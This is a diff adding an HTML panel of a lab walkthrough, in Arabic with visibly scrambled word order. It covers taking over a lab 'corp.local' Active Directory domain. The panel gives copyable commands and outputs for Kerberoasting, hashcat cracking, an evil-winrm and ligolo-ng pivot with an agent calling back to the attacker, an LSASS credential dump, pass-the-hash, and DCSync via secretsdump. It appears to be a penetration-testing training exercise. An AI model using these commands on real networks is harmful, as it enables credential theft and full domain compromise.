@@ -1,0 +1,111 @@
+<article class="lab-panel" id="labs-lab06" hidden>
+<h2 class="lab-panel-title" data-i18n="labs.lab06_title" data-i18n-html="1">lab06</h2>
+<div class="lab-body">
+<p>· 6 لابتفاعلي corp.local — AD Pivot</p>
+<p>CLIENT01 تبدأبكريدتمستخدمعاديعلى، DC مشيناتومنها 3 فيه corp.local دومين</p>
+<h2>، DC علىالـ DCSync ثم، Domain Admin وحساب LSASS إلىسحب، ligolo بـ pivot و Kerberoast من</h2>
+<p>معتنبيهاتنقاطالتحسين</p>
+<p>( Scope ) الشبكة 10.10.50.11 CLIENT01 (عندككريدت: jdoe:Autumn2026!) 10.10.50.12 WEB02 ( ماتوصلهمباشرة،) سيقمنتداخلي 10.10.50.10 DC01 (Domain Controller)</p>
+<p>. DC01 على Domain Admin : الهدفالنهائي</p>
+<h2>( Attack Chain ) ملخصالمسار</h2>
+<p>جردُمصادقيرسممساراتالدومين jdoe + BloodHound (rusthound-ce) 1</p>
+<h2>وهو roast قابلللـ svc_sql حسابالخدمة Kerberoast: GetUserSPNs -request</h2>
+<p><code>2</code></p>
+<p>AdminTo WEB02</p>
+<p>svc_sql:Summer2026! طلع hashcat -m 13100 ( كسر TGS) 3</p>
+<p>) Remote Management Users في jdoe( evil-winrm عبر ligolo-ng pivot من CLIENT01 4</p>
+<p>أدِمنمحليعلىالمشينالثاني WEB02: svc_sql (Pwn3d!) 5</p>
+<p>Domain Admin وهو backupadmin طلع LSASS: sekurlsa::logonpasswords 6</p>
+<h2>= الدومينسقط Administrator + krbtgt DCSync + PtH على DC01 7</h2>
+<p>( Authenticated Enum ) الجردالُمصادق 01 . مصادقةوجرد: قبلأيهجوم . معككريدتدومينعادي</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc smb 10.10.50.11 -u jdoe -p &#x27;Autumn2026!&#x27; --shares</code></pre></div>
+<p>[+] corp.local\jdoe ( مو،مستخدمعادي Pwn3d) SHARE PERMS IPC$ READ NETLOGON READ SYSVOL READ</p>
+<p>: ننتقلللجراف . دسم share مافيه</p>
+<p>rusthound-ce -d corp.local -u jdoe -p &#x27;Autumn2026!&#x27; -i 10.10.50.10 -c All -z</p>
+<p>. DC مالهمسارمباشرللـ jdoe</p>
+<h2>. Kerberoastable ُمعّلم svc_sql حسابالخدمة</h2>
+<p>. WEB02 → AdminTo هو svc_sql و</p>
+<p>) تنبيهمهم (نقطةتحسين</p>
+<p>فالأولوية،إنتمعككريدتصالح . تستخدمهلماماعندككريدتوتبيتلتقطهاشاتمنالشبكة responder . آخرالحلولموضمنها responder و،جردُمصادقأولًا:دايم</p>
+<h2>وكسرالهاش Kerberoast 02</h2>
+<p>: نطلبتذكرةالخدمة، roast قابلللـ svc_sql بماإن</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>impacket-GetUserSPNs corp.local/jdoe:&#x27;Autumn2026!&#x27; -dc-ip 10.10.50.10 -request</code></pre></div>
+<p>SPN Name MSSQLSvc/web02.corp.local:1433 svc_sql $krb5tgs$23$*svc_sql$CORP.LOCAL$...</p>
+<p>:offline نكسره</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>hashcat -m 13100 svc_sql.tgs /usr/share/wordlists/rockyou.txt</code></pre></div>
+<p>$krb5tgs$23$*svc_sql$...:Summer2026!</p>
+<p>: نتحققمنالكريدت</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc ldap 10.10.50.10 -u svc_sql -p &#x27;Summer2026!&#x27;</code></pre></div>
+<pre class="lab-output"><code>[+] corp.local\svc_sql:Summer2026!</code></pre>
+<p>) تنبيهمهم (نقطةتحسين</p>
+<h2>فالطريقة، ُمشّفربمفتاححسابالخدمة TGS هوبلوك . NTLM ) موهاش$krb5tgs$ ( Kerberoast هاشالـ</h2>
+<p>.) hex حرف 32( NTLM يبيهاش PtH ) لأن PtH ( ماتقدرتمّرره . تكسرهعشانتطّلعالباسوورد: الوحيدة</p>
+<p>كسر ( PtH ) تمرير نوعالهاش نعم ✅ نعم ✅ )hex 32( NTLM</p>
+<h2>✅ فقطالكسر ❌ لا Kerberoast $krb5tgs$</h2>
+<p>✅ فقطالكسر ❌ لا AS-REP $krb5asrep$</p>
+<p>. = مّرر NTLM . = اكسر Roast : القاعدةالذهبية</p>
+<p>إلىالشبكةالداخلية Pivot الـ 03 عضوفي jdoe و . CLIENT01 بورتاتهتنفتحبسمنشبكة، علىسيقمنتداخلي WEB02 : WinRM عبر CLIENT01 فنقدرندخل Remote Management Users</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>evil-winrm -i 10.10.50.11 -u jdoe -p &#x27;Autumn2026!&#x27;</code></pre></div>
+<p>:) relay علىجهازك (الـ ligolo-ng نجّهز</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo ip tuntap add user kali mode tun ligolo
+sudo ip link set ligolo up
+./proxy -selfcert</code></pre></div>
+<p>: ونشّغلهمنفصلعشانالجلسةماتتجمد WinRM نرفعالعميلعبر</p>
+<p>upload agent.exe Start-Process -WindowStyle Hidden agent.exe -ArgumentList &quot;-connect YOUR_IP:11601 -ignore-cert&quot;</p>
+<p>: نفّعلالجلسةوالمسار ligolo فيواجهة</p>
+<p><code>session</code></p>
+<p><code>tunnel_start</code></p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo ip route add 10.10.50.0/24 dev ligolo</code></pre></div>
+<p>تنبيهمهم (نقطةتحسين )</p>
+<p>pivot مونفس . UAC bypass عميل ligolo يشتغلعاديمن evil-winrm غيرالتفاعلي (شّغلهمنفصل بـ ،) Start-Process ومايحتاج RDP ولاسطحمكتبولارفعصلاحيةمحلي = pivot . وصولشبكي . = UAC bypass رفعمستوىصلاحيةمحلي . لاتخلطبينهم .</p>
+<p>تنبيهمهم (نقطةتحسين )</p>
+<p>لاتعتمدعلى ping للتأكدمنوصولك . كثيرمشينات Windows تحجب ICMP بالفايروولوهيحّية . تحقق بفحصبورتفعلي nxc smb 10.10.50.12 :عبرالـ . pivot</p>
+<p>WEB02 04 امتلاك الحينتوصل . WEB02 نجّرب : svc_sql</p>
+<p>&#x27;!nxc smb 10.10.50.12 -u svc_sql -p &#x27;Summer2026</p>
+<p>)![+] corp.local\svc_sql (Pwn3d</p>
+<p>! Pwn3d يعني svc_sql أدِمنمحليعلى . WEB02 ندخلها:</p>
+<p>&#x27;!evil-winrm -i 10.10.50.12 -u svc_sql -p &#x27;Summer2026</p>
+<p>مشين 2 سقط . باقيالـ . DC</p>
+<p>05 سحب LSASS والبحثعنكريدتأقوى كأدِمنمحلي ،نتأكدمنالصلاحيةثمنسحب : LSASS</p>
+<p>whoami /priv # SeDebugPrivilege = Enabled</p>
+<p>privilege::debug sekurlsa::logonpasswords</p>
+<p>Username : backupadmin Domain : CORP</p>
+<pre class="lab-output"><code>NTLM : 2b576acbe6bcfda7294d6bd18041b8fe</code></pre>
+<p>: backupadmin نتحققمين</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc ldap 10.10.50.10 -u svc_sql -p &#x27;Summer2026!&#x27; --query &quot;(sAMAccountName=backupadmin)&quot; &quot;&quot;</code></pre></div>
+<p>memberOf: CN=Domain Admins,...</p>
+<p>طلعلكهاش .) (مهمةنسخاحتياطي WEB02 وكانمسّجلدخولعلى، Domain Admins عضوفي backupadmin . حقدومينأدِمن NTLM</p>
+<p>) تنبيهمهم (نقطةتحسين</p>
+<p>NTLM : وهذاعادي . NTLM فغالبًامايطلعباسووردواضح — يطلع،ُمطفأ WDigest الحديث Windows على . cleartext لاتتوقعدايم . تقدرتمّرره</p>
+<p>) تنبيهمهم (نقطةتحسين</p>
+<p>هو DC الليينقلكللـ . — هذاحسابمحلي DC باسووردالأدِمنالمحليماينفععلىالدومينولاعلىالـ / هاش . LSASS كريدتدومينيطلعمن</p>
+<p>DC01 سقوط 06 . كلواحدلهفائدة، مسارين . لدومينأدِمن NTLM معكهاش</p>
+<h2>) (سيطرةدائمة DCSync — 1 مسار</h2>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>impacket-secretsdump -hashes :2b576acbe6bcfda7294d6bd18041b8fe \</code></pre></div>
+<p>corp.local/backupadmin@10.10.50.10</p>
+<pre class="lab-output"><code>Administrator:500:...:aad3b...:e3f9a...:::
+krbtgt:502:...:aad3b...:a1b2c3...::: ← Golden Ticket</code></pre>
+<p>DC — شلتفاعليعلىالـ 2 مسار</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>evil-winrm -i 10.10.50.10 -u backupadmin -H 2b576acbe6bcfda7294d6bd18041b8fe</code></pre></div>
+<pre class="lab-output"><code>*Evil-WinRM* PS C:\&gt; whoami
+corp\backupadmin
+*Evil-WinRM* PS C:\&gt; type C:\Users\Administrator\Desktop\proof.txt</code></pre>
+<p>الدومينسقطبالكامل .</p>
+<h2>القاعدةالذهبية :هاش NTLM لدومينأدِمن = PtH للشلالتفاعلي DCSync +للسيطرةالدائمة ( → krbtgt</h2>
+<p>.) Golden Ticket</p>
+<p>07 القواعدالذهبية ) ( Cheat Sheet التصحيح / القاعدةالذهبية الموقف / وشفكرتفيه</p>
+<h2>$krb5tgs$و $krb5asrep$يتكسرونفقط PtH . للـ NTLM بس . تمريرهاش Kerberoast مباشرة</h2>
+<p>عميل ligolo يشتغلمن WinRM بدونسطحمكتبولارفعصلاحية ≠ pivot . تبي UAC bypass / RDP عشانالـ . UAC bypass pivot</p>
+<p>ICMP غالبًامحجوب . افحصبورتفعلي ( ) nxc smb عبرالـ . pivot ping للتأكدمنالوصول</p>
+<p>الحسابالمحليماينفععلىالدومين . لازمكريدتدومينمن . LSASS محليعلىالـ DC استخدامهاشأدِمن ُ WDigest مطفأعلىالحديث . توّقع ، NTLM وهويكفيللـ . PtH LSASS توّقع cleartext من يبيهاش / NTLM مفتاح AES لحسابالخدمة ،موبلوك TGS المشّفر . Silver Ticket بالهاشالليمعك</p>
+<p>اسأل :مين؟ (قروبات ) +وشيقدر؟ ( + ) BloodHound وينيدخل؟ كلكريدتجديد ( &gt; nxc smb &lt;range ودّور !.) Pwn3d</p>
+<p>نقاطقوةممتازةظهرتعندك</p>
+<p>اخترتالجردالُمصادق ( ) BloodHound قبلأيهجوم . تخطيت hydra لأنماعندكأسماءمستخدمين (ضوضاء +قفلحسابات ).</p>
+<h2>تخطيت DCSync بدريلأناليوزرمايملكالصلاحية .</h2>
+<h2>فكرةالـ Kerberoast طلعتمنكإنت .</h2>
+<p>اخترت ligolo للـ pivot واستخدمتالـ . checklist</p>
+<h2>فهمتإنهاشدومينأدِمن = دخول ( + ) PtH سيطرة ( .) DCSync</h2>
+<p>قصدتتكسرهاشالأدِمنعلىجنبللاستفادة / إعادةالاستخدام — عادةتوثيقممتازة .</p>
+</div>
+<p class="lab-pdf-dl"><a href="labs/lab06-corp-adpivot-walkthrough-darkmode.pdf" download>Download original PDF</a></p>
+</article>
